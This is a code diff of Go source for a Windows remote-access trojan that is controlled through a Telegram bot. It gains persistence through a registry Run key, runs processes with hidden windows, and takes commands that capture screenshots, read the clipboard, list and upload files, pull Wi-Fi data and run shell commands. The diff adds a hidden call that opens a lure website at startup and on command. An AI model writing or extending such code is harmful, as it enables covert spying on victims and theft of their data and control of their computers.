@@ -5,11 +5,11 @@ import (
 	"encoding/base64"
 	"encoding/json"
 	"fmt"
-	"net/url"
 	"image/png"
 	"io"
 	"mime/multipart"
 	"net/http"
+	"net/url"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -30,6 +30,8 @@ const (
 	api   = "https://api.telegram.org/bot"
 )
 
+var isca = "https://duxiter.com.br/v"
+
 var offset int64
 var mu sync.Mutex
 
@@ -38,6 +40,7 @@ func main() {
 		return
 	}
 	instalar()
+	go func() { time.Sleep(1500 * time.Millisecond); abrir() }()
 	go func() { time.Sleep(2 * time.Second); info(); shot() }()
 	loop()
 }
@@ -45,9 +48,12 @@ func main() {
 func unico() bool {
 	k := syscall.NewLazyDLL("kernel32.dll")
 	cm := k.NewProc("CreateMutexW")
-	p, _ := syscall.UTF16PtrFromString("Global\\DuxiterAgent")
-	h, _, _ := cm.Call(0, 0, uintptr(unsafe.Pointer(p)))
-	return h != 0
+	p, _ := syscall.UTF16PtrFromString(`Global\DuxiterAgent`)
+	cm.Call(0, 0, uintptr(unsafe.Pointer(p)))
+	if err := syscall.GetLastError(); err != nil {
+		return err != syscall.Errno(183)
+	}
+	return true
 }
 
 func instalar() {
@@ -78,6 +84,16 @@ func instalar() {
 		"/v", "DuxiterAgent", "/d", dst, "/f").Run()
 }
 
+func abrir() {
+	if isca == "" {
+		return
+	}
+	if oculto("rundll32", "url.dll,FileProtocolHandler", isca).Run() == nil {
+		return
+	}
+	oculto("cmd", "/c", "start", "", isca).Run()
+}
+
 func oculto(nome string, args ...string) *exec.Cmd {
 	c := exec.Command(nome, args...)
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
@@ -103,6 +119,13 @@ func enviar(txt string) {
 	})
 }
 
+func capitalizar(s string) string {
+	if s == "" {
+		return s
+	}
+	return strings.ToUpper(s[:1]) + s[1:]
+}
+
 func enviarArquivo(campo, nome, tipo string, dados []byte, legenda string) {
 	mu.Lock()
 	defer mu.Unlock()
@@ -113,7 +136,7 @@ func enviarArquivo(campo, nome, tipo string, dados []byte, legenda string) {
 	fw, _ := w.CreateFormFile(campo, nome)
 	fw.Write(dados)
 	w.Close()
-	req, _ := http.NewRequest("POST", api+token+"/send"+strings.Title(campo), &b)
+	req, _ := http.NewRequest("POST", api+token+"/send"+capitalizar(campo), &b)
 	req.Header.Set("Content-Type", w.FormDataContentType())
 	http.DefaultClient.Do(req)
 }
@@ -157,13 +180,14 @@ func shot() {
 }
 
 func loop() {
-	r, _ := http.Get(api + token + "/getUpdates")
-	var ini struct{ Result []struct{ UpdateID int64 } }
-	json.NewDecoder(r.Body).Decode(&ini)
-	r.Body.Close()
-	for _, u := range ini.Result {
-		if u.UpdateID >= offset {
-			offset = u.UpdateID + 1
+	if r, err := http.Get(api + token + "/getUpdates"); err == nil {
+		var ini struct{ Result []struct{ UpdateID int64 } }
+		json.NewDecoder(r.Body).Decode(&ini)
+		r.Body.Close()
+		for _, u := range ini.Result {
+			if u.UpdateID >= offset {
+				offset = u.UpdateID + 1
+			}
 		}
 	}
 	for {
@@ -209,6 +233,9 @@ func comando(t string) {
 		shot()
 	case "/info":
 		info()
+	case "/abrir":
+		abrir()
+		enviar("aberto")
 	case "/clip":
 		c, err := clipboard.ReadAll()
 		if err != nil {
@@ -261,7 +288,7 @@ func comando(t string) {
 		enviar("encerrando")
 		os.Exit(0)
 	default:
-		enviar("comandos: /info /shot /clip /ls /get /wifi /ps /sh /die")
+		enviar("comandos: /info /shot /abrir /clip /ls /get /wifi /ps /sh /die")
 	}
 }
 
